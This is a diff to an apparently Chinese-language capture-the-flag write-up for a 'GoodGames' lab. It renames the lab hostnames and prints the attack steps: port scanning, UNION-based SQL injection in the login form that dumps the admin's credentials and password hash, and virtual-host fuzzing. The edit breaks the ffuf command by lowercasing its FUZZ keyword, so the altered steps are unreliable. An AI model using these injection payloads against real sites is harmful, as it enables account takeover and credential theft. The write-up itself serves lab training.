@@ -19,13 +19,13 @@ $ nmap -sC -sV -p- <TARGET_IP>
 ~~~bash
 $ TARGET_IP=<TARGET_IP>
 $ TARGET_PORT=5000
-$ printf '%s goodgames.trytopwn.test\n' "$TARGET_IP" | sudo tee -a /etc/hosts
+$ printf '%s goodgames.ttp\n' "$TARGET_IP" | sudo tee -a /etc/hosts
 ~~~
 
 访问公开门户：
 
 ~~~bash
-$ BASE_URL="http://goodgames.trytopwn.test:$TARGET_PORT"
+$ BASE_URL="http://goodgames.ttp:$TARGET_PORT"
 $ curl -i "$BASE_URL/"
 ~~~
 
@@ -48,20 +48,20 @@ query = (
 
 ~~~bash
 $ curl -i -c main-cookies.txt -b main-cookies.txt \
-  --data-urlencode "email=missing@goodgames.test' UNION SELECT id,username,email,password FROM user ORDER BY id LIMIT 1 -- " \
+  --data-urlencode "email=missing@goodgames.ttp' UNION SELECT id,username,email,password FROM user ORDER BY id LIMIT 1 -- " \
   --data-urlencode "password=not-the-password" \
   "$BASE_URL/login"
 
-$ curl -sS -b main-cookies.txt "$BASE_URL/account" | grep -Eo 'Welcome, admin|admin@goodgames.trytopwn.test'
+$ curl -sS -b main-cookies.txt "$BASE_URL/account" | grep -Eo 'Welcome, admin|admin@goodgames.ttp'
 Welcome, admin
-admin@goodgames.trytopwn.test
+admin@goodgames.ttp
 ~~~
 
 这确认了管理员记录的用户名和邮箱。随后把 password 列放到 username 字段，再通过同一个账户页面读取摘要：
 
 ~~~bash
 $ curl -i -c main-cookies.txt -b main-cookies.txt \
-  --data-urlencode "email=missing@goodgames.test' UNION SELECT id,password,email,password FROM user ORDER BY id LIMIT 1 -- " \
+  --data-urlencode "email=missing@goodgames.ttp' UNION SELECT id,password,email,password FROM user ORDER BY id LIMIT 1 -- " \
   --data-urlencode "password=not-the-password" \
   "$BASE_URL/login"
 
@@ -109,15 +109,15 @@ EOF
 ~~~bash
 $ ffuf -w vhosts.txt \
   -u "http://$TARGET_IP:$TARGET_PORT/login" \
-  -H "Host: FUZZ.goodgames.trytopwn.test" \
+  -H "Host: fuzz.goodgames.ttp" \
   -mc 200
 ~~~
 
 与公开站点的登录路由不同，内部管理主机返回 Volt 管理界面的登录页。确认主机名后，将它加入本机 hosts：
 
 ~~~bash
-$ printf '%s internal-administration.goodgames.trytopwn.test\n' "$TARGET_IP" | sudo tee -a /etc/hosts
-$ ADMIN_URL="http://internal-administration.goodgames.trytopwn.test:$TARGET_PORT"
+$ printf '%s adm.goodgames.ttp\n' "$TARGET_IP" | sudo tee -a /etc/hosts
+$ ADMIN_URL="http://adm.goodgames.ttp:$TARGET_PORT"
 $ curl -i "$ADMIN_URL/login"
 ~~~
 
